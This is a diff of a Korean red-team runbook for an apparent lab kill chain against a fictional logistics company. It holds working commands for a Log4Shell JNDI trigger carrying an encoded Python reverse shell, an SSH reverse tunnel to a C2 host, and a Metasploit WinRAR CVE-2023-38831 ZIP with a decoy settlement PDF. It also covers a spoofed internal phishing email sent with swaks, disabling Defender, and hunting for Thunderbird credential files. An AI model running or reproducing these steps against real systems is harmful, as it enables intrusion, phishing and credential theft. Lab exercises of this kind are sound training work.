@@ -4,47 +4,128 @@
 
 ---
 
-## 0. ZIP 빌드 (Kali)
+## 0. tmux 창 구성 (Kali)
 
 ```
-cd ~/skylogis-killchain && python3 stage2-phishing-winrar/01-build-cve-2023-38831.py
-```
-
-> `build/` 폴더에 ZIP + payload.cmd 생성. SHA-256 기록.
-
----
-
-## 1. 메일 서버 탐색 (웹 EC2 리버스셸)
-
-> properties에서 DB=10.20.30.20, API=10.20.30.30 확인했으니 같은 대역 스캔
-
-```
-for i in 1 10 20 30 40 50; do nc -zv -w1 10.20.30.$i 25 2>&1; done
-```
-
-> 10.20.30.10에서 SMTP 25 열림 → 내부 메일 서버 발견
-
----
-
-## 2. swaks + ZIP 반입 준비 (Kali)
-
-Stage 1 rogue-jndi를 Ctrl+C로 끄고 (tmux:jndi), 같은 창에서:
-
-```
-cp /usr/bin/swaks ~/skylogis-killchain/stage2-phishing-winrar/build/
-cp ~/skylogis-killchain/stage2-phishing-winrar/build/2026*.zip ~/skylogis-killchain/stage2-phishing-winrar/build/settlement.zip
-cd ~/skylogis-killchain/stage2-phishing-winrar/build && python3 -m http.server 8888
+tmux new-session -d -s stage2 -n tunnel
+tmux new-window -t stage2 -n listener
+tmux new-window -t stage2 -n jndi
+tmux new-window -t stage2 -n trigger
+tmux attach -t stage2
 ```
 
 ---
 
-## 3. swaks + ZIP 다운로드 (웹 EC2 리버스셸)
+## 1. SSH 리버스 터널 (tmux:tunnel)
 
 ```
-curl -s http://10.30.10.20:8888/swaks -o /tmp/swaks && chmod +x /tmp/swaks
+ssh -N -R 0.0.0.0:1389:localhost:1389 -R 0.0.0.0:8888:localhost:8888 -R 0.0.0.0:4444:localhost:4444 -i ~/.ssh/id_ed25519 ubuntu@43.201.74.223
 ```
 
-> Kali에서 빌드된 ZIP을 `settlement.zip`으로 복사해 HTTP 서버에 올려둔다.
+> 포트 충돌 시 먼저 정리:
+> `ssh -i ~/.ssh/id_ed25519 ubuntu@43.201.74.223 "sudo fuser -k 1389/tcp 8888/tcp 4444/tcp"`
+
+---
+
+## 2. nc 리스너 (tmux:listener)
+
+```
+nc -lvnp 4444
+```
+
+---
+
+## 3. rogue-jndi (tmux:jndi)
+
+```
+java -jar /opt/rogue-jndi/target/RogueJndi-1.1.jar --command "python3 -c exec(__import__('base64').b64decode(b'aW1wb3J0IHNvY2tldCxzdWJwcm9jZXNzLG9zO3M9c29ja2V0LnNvY2tldCgpO3MuY29ubmVjdCgoIjEwLjMwLjEwLjIwIiw0NDQ0KSk7b3MuZHVwMihzLmZpbGVubygpLDApO29zLmR1cDIocy5maWxlbm8oKSwxKTtvcy5kdXAyKHMuZmlsZW5vKCksMik7c3VicHJvY2Vzcy5jYWxsKFsiL2Jpbi9iYXNoIiwiLWkiXSk=').decode())" --hostname 10.30.10.20 --ldapPort 1389 --httpPort 8888
+```
+
+---
+
+## 4. JNDI 트리거 → 웹 EC2 셸 획득 (tmux:trigger)
+
+```
+curl -sk "https://skylogis.co/api/shipments?trackingNo=SL-202612-000001" -H 'X-Api-Version: ${jndi:ldap://10.30.10.20:1389/o=reference}' -o /dev/null -w "%{http_code}"
+```
+
+> tmux:listener에 웹 EC2 셸 연결 확인
+
+---
+
+## 5. 미끼 PDF 생성 (Kali 새 터미널)
+
+```
+mkdir -p /tmp/cve-test
+python3 -c "
+stream=(b'BT\n/F1 18 Tf\n150 720 Td\n(SkyLogis Co., Ltd.) Tj\n'
+b'/F1 14 Tf\n0 -35 Td\n(2026. 12. Settlement Summary) Tj\n'
+b'/F1 11 Tf\n0 -50 Td\n(Document ID : FIN-2026-1209-003) Tj\n'
+b'0 -20 Td\n(Date        : 2026-12-09) Tj\n'
+b'0 -20 Td\n(Department  : Management Support) Tj\n'
+b'0 -20 Td\n(Prepared by : Lee Junho) Tj\n0 -40 Td\n'
+b'/F1 12 Tf\n(Item                          Amount \\\\(KRW\\\\)) Tj\n'
+b'0 -5 Td\n(________________________________________) Tj\n'
+b'0 -18 Td\n(Transport revenue          142,350,000) Tj\n'
+b'0 -18 Td\n(Warehouse fees              38,700,000) Tj\n'
+b'0 -18 Td\n(Partner settlement         -95,200,000) Tj\n'
+b'0 -18 Td\n(Operating expenses         -31,480,000) Tj\n'
+b'0 -5 Td\n(________________________________________) Tj\n'
+b'0 -18 Td\n(Net total                   54,370,000) Tj\n'
+b'0 -40 Td\n/F1 10 Tf\n'
+b'(Please review the above and reply by end of business today.) Tj\nET\n')
+slen=len(stream);objs=[];body=b'%PDF-1.4\n'
+objs.append(len(body));body+=b'1 0 obj<</Type/Catalog/Pages 2 0 R>>endobj\n'
+objs.append(len(body));body+=b'2 0 obj<</Type/Pages/Kids[3 0 R]/Count 1>>endobj\n'
+objs.append(len(body));body+=b'3 0 obj<</Type/Page/MediaBox[0 0 612 792]/Parent 2 0 R/Resources<</Font<</F1 4 0 R>>>>/Contents 5 0 R>>endobj\n'
+objs.append(len(body));body+=b'4 0 obj<</Type/Font/Subtype/Type1/BaseFont/Helvetica>>endobj\n'
+objs.append(len(body));body+=b'5 0 obj<</Length '+str(slen).encode()+b'>>\nstream\n'+stream+b'endstream\nendobj\n'
+xref_pos=len(body);xref=b'xref\n0 6\n0000000000 65535 f \n'
+for o in objs:xref+=f'{o:010d} 00000 n \n'.encode()
+xref+=b'trailer<</Size 6/Root 1 0 R>>\nstartxref\n'+str(xref_pos).encode()+b'\n%%EOF'
+open('/tmp/cve-test/report.pdf','wb').write(body+xref)
+print('PDF created')
+"
+```
+
+---
+
+## 6. Metasploit ZIP 빌드 (Kali 새 터미널)
+
+```
+msfconsole -q
+```
+
+```
+use exploit/windows/fileformat/winrar_cve_2023_38831
+set INPUT_FILE /tmp/cve-test/report.pdf
+set FILENAME report.pdf
+set OUTPUT_FILE cve-msf.zip
+set PAYLOAD windows/x64/shell_reverse_tcp
+set LHOST 10.30.10.20
+set LPORT 4444
+exploit
+exit
+```
+
+---
+
+## 7. ZIP 반입 준비 (Kali)
+
+rogue-jndi(tmux:jndi)를 Ctrl+C로 끄고, 같은 창에서:
+
+```
+cp ~/.msf4/local/cve-msf.zip /tmp/cve-test/settlement.zip
+cd /tmp/cve-test && python3 -m http.server 8888
+```
+
+---
+
+## 8. swaks + ZIP 다운로드 (웹 EC2 리버스셸)
+
+```
+curl -s -o /tmp/swaks https://raw.githubusercontent.com/jetmore/swaks/develop/swaks && chmod +x /tmp/swaks
+```
 
 ```
 curl -s -o /tmp/settlement.zip http://10.30.10.20:8888/settlement.zip
@@ -59,18 +140,19 @@ ls -la /tmp/swaks "/tmp/12월 결산 제출 문서.zip"
 
 ---
 
-## 4. 피싱 메일 발송 (웹 EC2 리버스셸)
+## 9. 피싱 메일 발송 (웹 EC2 리버스셸)
 
 ```
 /tmp/swaks --to kang.hw@skylogis.co --from lee.jh@skylogis.co --server 10.20.30.10 --port 25 --h-From "이준호 <lee.jh@skylogis.co>" --h-Subject "12월 결산 서류 보내드립니다" --body "강현우 대리님, 안녕하세요. 물류운영팀 이준호입니다. 요청하신 12월 결산 관련 서류 정리하여 첨부드립니다. 확인 후 회신 부탁드립니다. 감사합니다." --attach "@/tmp/12월 결산 제출 문서.zip"
 ```
 
-> `250 Queued` 확인. base64 블록이 긴지(ZIP 내용) 짧은지(경로 문자열) 확인.
+> `250 Queued` 확인.
 
 ---
 
-## 5. 리스너 전환 (Kali)
+## 10. 리스너 전환 (Kali)
 
+rogue-jndi 다시 띄울 필요 없음. HTTP 서버(8888)를 Ctrl+C로 끄고.
 Stage 1 nc를 Ctrl+C로 끄고 (tmux:listener), 같은 창에서:
 
 ```
@@ -79,16 +161,20 @@ nc -lvnp 4444
 
 ---
 
-## 6. 사용자 행위 (SKY-PC01 — 강현우 역할)
+## 11. 사용자 행위 (SKY-PC01 — 강현우 역할)
+
+> Defender 실시간 보호를 먼저 꺼야 한다: Windows 보안 → 바이러스 및 위협 방지 → 설정 관리 → 실시간 보호 끄기
 
 1. Thunderbird 열기 → `kang.hw@skylogis.co` 메일 확인
-2. 첨부 `12월 결산 제출 문서.zip` 저장
-3. WinRAR로 열기 → `결산 요청서.pdf` 더블클릭 (압축 풀지 않고 WinRAR 안에서)
+2. 첨부 `12월 결산 제출 문서.zip` 저장 또는 열기
+3. WinRAR로 열기 → `report.pdf` 더블클릭 (압축 풀지 않고 WinRAR 안에서)
 4. 더블클릭 시각 기록 (UTC)
+
+> Kali nc에 `C:\Users\EMP-014\Downloads>` 셸 도착 확인
 
 ---
 
-## 7. PC 정찰 (Kali ncat에 도착한 SKY-PC01 셸)
+## 12. PC 정찰 (Kali nc에 도착한 SKY-PC01 셸)
 
 ```
 whoami /all
@@ -106,8 +192,34 @@ dir "%APPDATA%\Thunderbird\Profiles\" /s /b | findstr logins.json
 
 ## 완료 확인
 
+- [ ] 미끼 PDF 생성 (결산 보고서 형태)
+- [ ] Metasploit ZIP 빌드 (LHOST=10.30.10.20)
 - [ ] swaks + ZIP 반입 성공
 - [ ] 피싱 메일 발송 완료 (250 Queued)
 - [ ] SKY-PC01 리버스셸 획득 (EMP-014 강현우)
 - [ ] PC 정찰 완료 (도메인 정보)
 - [ ] 시각 기록 (메일 발송, 클릭, 셸 연결)
+
+---
+
+## 참고: 네트워크 사전 설정
+
+Stage 2 실행 전 아래 설정이 완료되어 있어야 한다 (온프레미스 → C2 EC2 경로 개통):
+
+### Gateway EC2 iptables
+
+```
+sudo iptables -A FORWARD -s 10.20.0.0/16 -d 10.30.10.0/24 -j ACCEPT
+sudo iptables -A FORWARD -s 10.30.10.0/24 -d 10.20.0.0/16 -j ACCEPT
+sudo iptables -t nat -A POSTROUTING -s 10.20.0.0/16 -d 10.30.10.0/24 -j MASQUERADE
+```
+
+### Gateway EC2 Security Group
+
+- All traffic from `10.30.10.0/24` 인바운드 허용
+
+### C2 EC2 Security Group
+
+- TCP `4444` from `0.0.0.0/0` 인바운드 허용
+
+> iptables 룰은 EC2 재부팅 시 초기화됨. 영구 적용: `sudo iptables-save | sudo tee /etc/iptables/rules.v4`
